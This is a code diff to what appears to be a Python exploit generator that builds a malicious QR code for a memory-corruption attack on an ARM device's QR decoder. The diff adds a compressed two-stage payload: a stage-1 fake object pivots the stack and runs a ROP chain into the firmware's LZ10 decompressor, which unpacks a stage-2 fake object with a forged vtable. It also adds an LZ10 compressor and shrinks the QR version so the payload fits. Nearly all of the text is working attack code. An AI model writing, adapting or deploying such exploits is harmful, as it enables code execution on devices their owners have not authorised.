@@ -58,7 +58,10 @@ HTTP_SIZE = 0x1000
 # Payload object layout.
 PREFIX_LEN = 0x03
 OBJ_LEN = 0x218
-FIRST_SEGMENT_LEN = PREFIX_LEN + OBJ_LEN
+STAGE1_OBJ_LEN = 0x60
+STAGE1_BLOB_OFF = 0x90
+DST = B + 0x400
+OUT_SIZE = B + 0x3FC
 
 INITIAL_STACK_OFF = 0x078
 # PIVOT contexts: +0x00..+0x0C = R0..R3, +0x34 = stack top,
@@ -75,8 +78,11 @@ CTX_RECV = P + 0x1C0
 # Begin is a leaf function, so those registers are not read.
 URL_OFF = CTX_BEGIN - P + 0x10
 
+# LZ10 decompress(dst, &out_size, capacity, src).
+DECOMPRESS_FUNC = 0x0016734C
+
 # QR image configuration.
-QR_VERSION = 17
+QR_VERSION = 15
 QR_ECC = ERROR_CORRECT_L
 QR_MASK = 1
 
@@ -90,13 +96,13 @@ def p32(buf, off, val):
     struct.pack_into("<I", buf, off, val)
 
 
-def build_fake_object():
+def build_fake_object(object_addr):
     b = bytearray(OBJ_LEN)
-    object_addr = P
+    CTX_OPEN = object_addr + 0x0D0
+    CTX_BEGIN = object_addr + 0x178
+    CTX_RECV = object_addr + 0x1C0
 
-    # First-stage object. sub_12AB70 reads [P], then [P+0x40], and calls PIVOT.
-    # P+0x20..P+0x74 doubles as the fake vtable (base = P+0x20).
-    # Slots not used by the chain must return safely (RET_LR = BX LR).
+    # Stage-2 object, decompressed to object_addr (DST).
     p32(b, 0x00, object_addr + 0x20)
     p32(b, 0x14, 1)  # object data field, not used by the chain
     for off in range(0x20, 0x78, 4):
@@ -212,12 +218,108 @@ def build_fake_heap_header():
     return b
 
 
-def build_first_segment():
-    b = bytearray(FIRST_SEGMENT_LEN)
-    b[0:PREFIX_LEN] = b'\xEC' * PREFIX_LEN
-    blk = build_fake_object()
-    b[PREFIX_LEN:PREFIX_LEN + len(blk)] = blk
+def lz10_compress(data):
+    # Greedy LZ10: 3..18-byte matches, 12-bit displacement.
+    out = bytearray()
+    flags = 0
+    flag_count = 0
+    tokens = bytearray()
+    i = 0
+    n = len(data)
+    while i < n:
+        best_len = 0
+        best_disp = 0
+        start = max(0, i - 4096)
+        for j in range(i - 1, start - 1, -1):
+            if data[j] != data[i]:
+                continue
+            length = 0
+            while (length < 18 and i + length < n
+                   and data[j + length] == data[i + length]):
+                length += 1
+            if length > best_len:
+                best_len = length
+                best_disp = i - j
+                if length == 18:
+                    break
+        if best_len >= 3:
+            flags |= 0x80 >> flag_count
+            disp = best_disp - 1
+            tokens.append(((best_len - 3) << 4) | (disp >> 8))
+            tokens.append(disp & 0xFF)
+            i += best_len
+        else:
+            tokens.append(data[i])
+            i += 1
+        flag_count += 1
+        if flag_count == 8:
+            out.append(flags)
+            out.extend(tokens)
+            flags = 0
+            flag_count = 0
+            tokens.clear()
+    if flag_count:
+        out.append(flags)
+        out.extend(tokens)
+    return bytes(out)
+
+
+def build_compressed_blob(stage2):
+    # Level-5 block header: (decompressed size << 3) | 1 (LZ10).
+    data = lz10_compress(stage2)
+    return struct.pack("<I", (len(stage2) << 3) | 1) + data
+
+
+def build_stage1(stack_addr):
+    b = bytearray(STAGE1_OBJ_LEN)
+    # [P]=P+0x20; [[P]+0x20]=[P+0x40]=PIVOT.
+    p32(b, 0x00, P + 0x20)
+    p32(b, 0x14, 1)  # object data field, as in the pre-LZ object
+    for off in range(0x20, STAGE1_OBJ_LEN, 4):
+        p32(b, off, RET_LR)
+    p32(b, 0x34, stack_addr)              # PIVOT: LR = new SP
+    p32(b, 0x38, POP_R0_TO_R3_R10_PC)     # PIVOT: LR after the call
+    p32(b, 0x3C, POP_R0_TO_R3_R10_PC)     # PIVOT: PC after the call
+    p32(b, 0x40, PIVOT)                   # [[P]+0x20]
     return b
+
+
+def build_first_segment():
+    stage2 = build_fake_object(DST)
+    blob = build_compressed_blob(stage2)
+
+    stage1_off = PREFIX_LEN
+    stack_off = stage1_off + STAGE1_OBJ_LEN
+    blob_off = stack_off + 0x30
+    blob_end = blob_off + len(blob)
+    while (B + 0x25 + stack_off) & 3:
+        stack_off += 1
+        blob_off = stack_off + 0x30
+        blob_end = blob_off + len(blob)
+    stack_addr = B + 0x25 + stack_off
+
+    segment_len = max(blob_end, stage1_off + 0x188)
+    stage1 = build_stage1(stack_addr)
+    first = bytearray(segment_len)
+    first[0:PREFIX_LEN] = b'\xEC' * PREFIX_LEN
+    first[stage1_off:stage1_off + len(stage1)] = stage1
+    first[blob_off:blob_off + len(blob)] = blob
+
+    # Stage-1 stack: decompressor frame, then the PIVOT frame into stage 2.
+    # R0=dst, R1=&out_size, R2=capacity, R3=src.
+    p32(first, stack_off + 0x00, DST)
+    p32(first, stack_off + 0x04, OUT_SIZE)
+    p32(first, stack_off + 0x08, OBJ_LEN)
+    p32(first, stack_off + 0x0C, P + STAGE1_BLOB_OFF)
+    p32(first, stack_off + 0x10, 0)
+    p32(first, stack_off + 0x14, DECOMPRESS_FUNC)
+    p32(first, stack_off + 0x18, DST)
+    p32(first, stack_off + 0x1C, 0)
+    p32(first, stack_off + 0x20, 0)
+    p32(first, stack_off + 0x24, 0)
+    p32(first, stack_off + 0x28, 0)
+    p32(first, stack_off + 0x2C, PIVOT)
+    return first
 
 
 def build_declared_lengths(total):
@@ -230,21 +332,19 @@ def build_declared_lengths(total):
     return out
 
 
-DECLARED_LENGTHS = build_declared_lengths(N - (B + 0x25) - FIRST_SEGMENT_LEN)
-
-
 def build_bitstream():
     bits = []
+    segment = build_first_segment()
 
     def put(val, n):
         for i in range(n - 1, -1, -1):
             bits.append((val >> i) & 1)
 
     put(0b0100, 4)
-    put(FIRST_SEGMENT_LEN, 16)
-    for by in build_first_segment():
+    put(len(segment), 16)
+    for by in segment:
         put(by, 8)
-    for count in DECLARED_LENGTHS:
+    for count in build_declared_lengths(N - (B + 0x25) - len(segment)):
         put(0b0011, 4)
         put(0, 4)
         put(0, 4)
